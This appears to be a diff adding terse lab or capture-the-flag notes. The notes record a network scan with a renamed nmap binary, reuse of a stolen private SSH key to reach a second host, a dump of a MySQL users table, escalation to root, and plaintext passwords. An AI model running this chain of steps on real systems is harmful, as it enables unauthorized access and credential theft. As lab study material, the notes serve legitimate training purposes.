@@ -1,0 +1,25 @@
+root@host1:/tmp# chmod 777 nmap-r00tk1t
+ifconfig -> default configurational network settings... Assume 
+./nmap-r00tk1t 172.16.20.0/24 -Pn
+cd /home/mike/.ssh/
+ls -al
+ssh -i id_rsa mike@172.16.20.6 -> yes 
+
+mike@host2:/tmp$ mysql -u mike -p password
+mysql> show databases;
+       use accounts; 
+       show tables;
+       select * from users; 
+       -> mike: password
+          root: ?????????
+exit
+su root 
+cd /root/
+ls -al
+unzip mike.zip; password: password
+
+root@host2:~#         
+
+root@host2 password: bjsig4868fgjjeog
+mike@host2 password: WhatAreYouDoingHere
+ 
